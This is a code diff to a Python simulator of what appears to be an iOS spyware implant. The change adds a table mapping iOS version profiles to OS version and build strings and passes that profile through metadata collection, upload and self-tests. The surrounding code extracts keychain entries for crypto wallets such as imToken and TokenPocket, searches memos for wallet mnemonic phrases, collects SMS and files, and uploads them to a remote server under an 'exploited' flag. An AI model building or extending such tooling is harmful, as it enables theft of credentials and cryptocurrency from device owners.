@@ -79,6 +79,36 @@ def offset_status_line(profile=None):
     u, t, sh, st, rt = offset_profile_values(profile)
     return "offsets=%d/%d sample=%d/%d runtime=%d" % (u, t, sh, st, rt)
 
+
+# 第 32 轮：metadata 的 os_version / os_build 跟着 --profile 的主版本走
+#   取值 = (os_version, os_build)；主版本未命中 → resolve_offset_profile 落 "15"（同 offsets 表的默认档）
+OS_VERSION_TABLE = {
+    "11": ("11.4.1", "15E302"),
+    "12": ("12.5.7", "16H81"),
+    "13": ("13.7", "17H35"),
+    "14": ("14.8.1", "18B121"),
+    "15": ("15.4.1", "19E258"),
+    "16": ("16.7.10", "20H350"),
+    "17": ("17.4", "21E219"),
+    "18": ("18.2", "22C152"),
+    "26": ("26.0", "23A344"),
+}
+
+
+def resolve_os_profile(profile=None):
+    """第 32 轮：profile（如 "17.4" / "iOS 18.2" / "26"）→ (os_version, os_build)。"""
+    return OS_VERSION_TABLE[resolve_offset_profile(profile)]
+
+
+def resolve_os_version(profile=None):
+    """第 32 轮：profile → metadata 的 os_version 串（缺省 "15" → "15.4.1"）。"""
+    return resolve_os_profile(profile)[0]
+
+
+def resolve_os_build(profile=None):
+    """第 32 轮：profile → metadata 的 os_build 串（缺省 "15" → "19E258"）。"""
+    return resolve_os_profile(profile)[1]
+
 # WalletKeychainExtractor::kWalletPatterns（agrp 子串 → 钱包名）
 WALLET_PATTERNS = [
     ("im.token", "imToken"), ("imtoken", "imToken"), ("tokenpocket", "TokenPocket"),
@@ -417,12 +447,13 @@ def collect_keychain_xml(root):
     return "\n".join(lines) + "\n"
 
 
-def collect_metadata(root):
+def collect_metadata(root, profile=None):
+    os_version, os_build = resolve_os_profile(profile)
     return json.dumps({
         "product": "iPhone13,4",
         "hardware": "D74AP",
-        "os_version": "15.4.1",
-        "os_build": "19E258",
+        "os_version": os_version,
+        "os_build": os_build,
         "udid": "00008101-001A2B3C4D5E6F70",
         "serial": "F2LZX0ABCDEF",
         "device_name": "iPhone",
@@ -561,7 +592,7 @@ COLLECTORS = [
 ]
 
 
-def do_upload(root, upload_base, type_):
+def do_upload(root, upload_base, type_, profile=None):
     uploaded = []
     results = []
 
@@ -586,7 +617,7 @@ def do_upload(root, upload_base, type_):
         send(name, filename, content)
 
     if not type_ or type_ == "metadata":
-        send("metadata", "metadata.json", collect_metadata(root))
+        send("metadata", "metadata.json", collect_metadata(root, profile))
     if not type_ or type_ == "keychain":
         send("keychain", "keychain.xml", collect_keychain_xml(root))
     if type_ == "filesystem":
@@ -667,7 +698,7 @@ class SimServer:
             elif cmd == "version":
                 conn.sendall((AGENT_VERSION + " " + offset_status_line(self.profile)).encode())
             elif cmd == "metadata":
-                conn.sendall(collect_metadata(self.root).encode())
+                conn.sendall(collect_metadata(self.root, self.profile).encode())
             elif cmd == "memo":
                 conn.sendall(collect_memo(self.root).encode())
             elif cmd == "sms":
@@ -687,7 +718,8 @@ class SimServer:
                 collect_filesystem(self.root, path, conn.sendall)
             elif cmd == "upload":
                 type_ = self._readline(conn, 2.0) or ""
-                conn.sendall(json.dumps(do_upload(self.root, self.upload_base, type_),
+                conn.sendall(json.dumps(do_upload(self.root, self.upload_base, type_,
+                                                         self.profile),
                                         ensure_ascii=False).encode())
         except Exception as e:  # 不因单个连接异常挂掉服务
             sys.stderr.write("handle error: %r\n" % (e,))
@@ -753,8 +785,12 @@ def selftest(root, upload_base=None, profile=None):
         "exploited " + off_line)
     add("version", off_line.count("=") == 3, AGENT_VERSION + " " + off_line)
 
-    meta = collect_metadata(root)
-    add("metadata", json.loads(meta).get("exploited") is True, "%d bytes" % len(meta))
+    meta = collect_metadata(root, profile)
+    mj = json.loads(meta)
+    exp_ver, exp_build = resolve_os_profile(profile)
+    add("metadata", mj.get("exploited") is True
+        and mj.get("os_version") == exp_ver and mj.get("os_build") == exp_build,
+        "os=%s build=%s %d bytes" % (mj.get("os_version"), mj.get("os_build"), len(meta)))
 
     m = collect_memo(root)
     add("memo", "<note>" in m and "ZNOTE" not in m and "助记词" in m, "%d bytes" % len(m))
@@ -786,7 +822,7 @@ def selftest(root, upload_base=None, profile=None):
         names = tf.getnames()
     add("filesystem", any("readme.txt" in n for n in names), str(names))
 
-    up = do_upload(root, upload_base, "")
+    up = do_upload(root, upload_base, "", profile)
     add("upload", up["status"] == "ok" and len(up["uploaded"]) >= 2,
         json.dumps({k: up[k] for k in ("status", "uploaded")}, ensure_ascii=False))
     return checks
